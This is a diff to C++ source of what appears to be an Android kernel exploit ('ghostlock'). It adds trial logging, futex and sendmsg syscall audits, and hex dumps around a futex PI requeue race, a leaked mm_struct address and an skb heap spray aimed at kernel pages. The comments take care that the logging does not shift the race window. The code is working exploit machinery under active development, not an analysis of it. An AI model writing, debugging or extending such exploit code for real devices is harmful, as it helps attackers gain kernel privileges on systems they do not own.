@@ -1,9 +1,12 @@
 #include "common.h"
 #include <cstdarg>
 #include "kernel/runtime_struct_offsets.h"
+#include "support/trial_log.hpp"
 
 #include <array>
 #include <string_view>
+#include <sys/stat.h>
+#include <sys/syscall.h>
 #include "route/route_policy.hpp"
 #include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
@@ -161,7 +164,35 @@ namespace ghostlock::support {
     long futex_op(uint32_t *uaddr, int32_t op, uint32_t val,
                   const void *timeout_or_value, uint32_t *uaddr2,
                   uint32_t val3) {
-        return syscall(SYS_futex, uaddr, op, val, timeout_or_value, uaddr2, val3);
+        /* pass6.2 per-syscall audit (owner addendum): entry/exit lines with
+         * args, ret, errno and the trial-log timestamp, durable before the
+         * call and after the return. Audited: the PI ops on the route path
+         * (LOCK_PI / UNLOCK_PI / CMP_REQUEUE_PI). The WAIT_REQUEUE_PI park is
+         * deliberately NOT audited here: an O_SYNC write between
+         * waiter_waiting.store(1) and the futex entry would shift the requeue
+         * race window. errno is preserved around both lines so caller-visible
+         * semantics are byte-identical. */
+        const int32_t cmd = op & FUTEX_CMD_MASK;
+        const bool audit = cmd == FUTEX_LOCK_PI || cmd == FUTEX_UNLOCK_PI ||
+                           cmd == FUTEX_CMP_REQUEUE_PI;
+        if (audit) {
+            const int saved = errno;
+            pr_info("FUTEXOP enter cmd=%d uaddr=%p val=%u uaddr2=%p val3=%u "
+                    "t=%lldus\n",
+                    cmd, static_cast<void *>(uaddr), val,
+                    static_cast<void *>(uaddr2), val3, trial_now_us());
+            errno = saved;
+        }
+        const long ret =
+                syscall(SYS_futex, uaddr, op, val, timeout_or_value, uaddr2, val3);
+        if (audit) {
+            const int saved = errno;
+            pr_info("FUTEXOP leave cmd=%d ret=%ld errno=%d word=%u t=%lldus\n",
+                    cmd, ret, saved, uaddr != nullptr ? *uaddr : 0u,
+                    trial_now_us());
+            errno = saved;
+        }
+        return ret;
     }
 
     long sched_setattr_tid(int32_t tid, int32_t nice_value) {
@@ -500,6 +531,7 @@ namespace ghostlock::support {
      * complete (CPP12h). Completion: add the framework, cover the early-exit
      * paths, then delete this comment and the residual row. */
     uintptr_t prepare_kernel_page(const memory::WriteRequest *request) {
+        trial_stage("spray_begin");
         struct timespec t_spray;
         clock_gettime(CLOCK_MONOTONIC, &t_spray);
         /* Release every userspace reference from the preceding write before the
@@ -630,6 +662,11 @@ namespace ghostlock::support {
         /* the tag nibble replaces bits 56-59; 0xf restores the canonical VA */
         leaked |= static_cast<uintptr_t>(0xf) << 56;
         (session::g_exploit_session.heap.current.last_mm_struct) = leaked;
+        /* pass6.2 (owner addendum item 5): spray/reclaim handshake detail -
+         * candidate (leaked mm_struct) address, the ORDER3 chunk base the
+         * payload is aimed at, and the page believed landed on. A landing miss
+         * is inferable from this side by comparing with the dump of the source
+         * windows (HEXMAP) taken at deposit time. */
         /* mm_structs live in the direct map */
         if (leaked == static_cast<uintptr_t>(-1) ||
             leaked < kernel::KERNELSNITCH_IDENTITY_START ||
@@ -644,6 +681,10 @@ namespace ghostlock::support {
         }
 
         uintptr_t base = leaked & ~(kernel::ORDER3_SIZE - 1);
+        pr_info("HEAP leak=%016zx base=%016zx send_size=%zu reclaim_sends=%u "
+                "believed=%016zx\n",
+                (size_t) leaked, (size_t) base, (size_t) kernel::SKB_SEND_SIZE,
+                kernel::SKB_RECLAIM_SENDS, (size_t) base);
         if (!prepare_skb_payload(base, request)) {
             snitch.reset();
             for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
@@ -672,7 +713,12 @@ namespace ghostlock::support {
         msg.msg_iov = &iov;
         msg.msg_iovlen = 1;
 
+        /* pass6.2: sendmsg audit (owner addendum item 2) - PCP shaping send.
+         * SYSCHK aborts with its own persisted error line on failure. */
+        pr_info("SENDMSG enter kind=pcp len=%zu t=%lldus\n",
+                (size_t) kernel::SKB_SEND_SIZE, trial_now_us());
         SYSCHK(sendmsg(pcp_shaping_sv[0], &msg, 0));
+        pr_info("SENDMSG leave kind=pcp ret=ok t=%lldus\n", trial_now_us());
 
         kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
         sched_yield();
@@ -707,13 +753,19 @@ namespace ghostlock::support {
         }
         session::g_exploit_session.heap.leak_memfd.reset();
         for (int32_t i = 0; i < kernel::SKB_RECLAIM_SENDS; i++) {
+            /* pass6.2: sendmsg audit (owner addendum item 2) - reclaim sends. */
+            pr_info("SENDMSG enter kind=reclaim idx=%d len=%zu t=%lldus\n", i,
+                    (size_t) kernel::SKB_SEND_SIZE, trial_now_us());
             errno = 0;
             ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
+            pr_info("SENDMSG leave kind=reclaim idx=%d ret=%zd errno=%d t=%lldus\n",
+                    i, sent, errno, trial_now_us());
             if (sent <= 0) {
                 break;
             }
         }
         pr_info("[spray] payload ready +%lldms\n", ms_since(&t_spray));
+        trial_stage("spray_ready");
         snitch.reset();
 
         for (size_t i = 0; i < prepare_ctx.childs.size(); i++) {
@@ -726,6 +778,7 @@ namespace ghostlock::support {
     }
 
     uintptr_t prepare_good_kernel_page(const memory::WriteRequest &request) {
+        trial_stage("prepare_page_begin");
         uint32_t max_attempts = session::g_exploit_session.profile.heap_prepare_max_attempts();
         struct timespec t_good;
         clock_gettime(CLOCK_MONOTONIC, &t_good);
@@ -756,6 +809,7 @@ namespace ghostlock::support {
                 } else {
                     pr_info("prepare_kernel_page ok attempt=%u +%lldms\n", attempt,
                             ms_since(&t_good));
+                    trial_stage("prepare_page_ok");
                     return base;
                 }
             }
@@ -800,6 +854,90 @@ namespace ghostlock::support {
             vdprintf(trace_fd, fmt, ap);
             va_end(ap);
             fsync(trace_fd);
+        }
+        /* pass6.2: crash-surviving persistent trial log
+         * (/data/local/tmp/ghostlock-app/trial.log - the app's work dir).
+         * Every gl_log/pr_* line is mirrored with a monotonic-ms + tid prefix
+         * and written as ONE O_SYNC write: durable at write() return, so the
+         * last persisted line always localizes the death point of a crashed
+         * trial. Truncate/create fresh on the first line of each process
+         * (one clean file per trial); 8 MB stop guard (LOG_TRUNCATED). */
+        {
+            static support::TrialLogSink trial;
+            static long long start_ms = -1;
+            static bool dir_tried = false;
+            if (!dir_tried) {
+                dir_tried = true;
+                (void) mkdir("/data/local/tmp/ghostlock-app", 0777);
+            }
+            if (trial.open("/data/local/tmp/ghostlock-app/trial.log")) {
+                char msg[kTrialLogLineMax];
+                va_start(ap, fmt);
+                const int n = vsnprintf(msg, sizeof(msg), fmt, ap);
+                va_end(ap);
+                if (n > 0) {
+                    struct timespec ts;
+                    clock_gettime(CLOCK_MONOTONIC, &ts);
+                    const long long now_ms =
+                            static_cast<long long>(ts.tv_sec) * 1000LL +
+                            static_cast<long long>(ts.tv_nsec / 1000000L);
+                    if (start_ms < 0) start_ms = now_ms;
+                    const std::size_t mlen =
+                            static_cast<std::size_t>(n) < sizeof(msg)
+                                ? static_cast<std::size_t>(n)
+                                : sizeof(msg) - 1;
+                    char line[kTrialLogLineMax];
+                    const std::size_t len = trial_log_format(
+                        line, sizeof(line), now_ms - start_ms,
+                        static_cast<long>(syscall(SYS_gettid)), msg, mlen);
+                    trial.write_line(line, len);
+                }
+            }
+        }
+    }
+
+    /* pass6.2 structured emitters: ride gl_log, so stdout/logcat/trace/trial
+     * all see them and the trial lines are durable per write. */
+    void trial_stage(const char *name) {
+        pr_info("STAGE:%s t=%lld\n", name ? name : "?", trial_now_us());
+    }
+
+    void trial_thread_event(const char *name, const char *event) {
+        pr_info("THREAD name=%s event=%s tid=%ld cpu=%d\n",
+                name ? name : "?", event ? event : "?",
+                static_cast<long>(syscall(SYS_gettid)), sched_getcpu());
+    }
+
+    void trial_futex_snap(const char *tag, const void *wait_word,
+                          const void *target_word, const void *chain_word) {
+        auto read_word = [](const void *p) -> long long {
+            return p != nullptr
+                       ? static_cast<long long>(__atomic_load_n(
+                             static_cast<const uint32_t *>(p),
+                             __ATOMIC_RELAXED))
+                       : -1;
+        };
+        pr_info("FUTEXSNAP tag=%s wait=%lld target=%lld chain=%lld\n",
+                tag ? tag : "?", read_word(wait_word), read_word(target_word),
+                read_word(chain_word));
+    }
+
+    void trial_hexmap(const char *tag, std::size_t base_off, const void *buf,
+                      std::size_t len) {
+        if (buf == nullptr) return;
+        const auto *p = static_cast<const unsigned char *>(buf);
+        char hex[65];
+        for (std::size_t off = 0; off < len; off += 32) {
+            std::size_t chunk = len - off;
+            if (chunk > 32) chunk = 32;
+            for (std::size_t i = 0; i < chunk; i++) {
+                static constexpr char digits[] = "0123456789abcdef";
+                hex[i * 2] = digits[p[off + i] >> 4];
+                hex[i * 2 + 1] = digits[p[off + i] & 0xf];
+            }
+            hex[chunk * 2] = 0;
+            pr_info("HEXMAP tag=%s off=%06zx %s\n", tag ? tag : "?",
+                    base_off + off, hex);
         }
     }
 } // namespace ghostlock::support
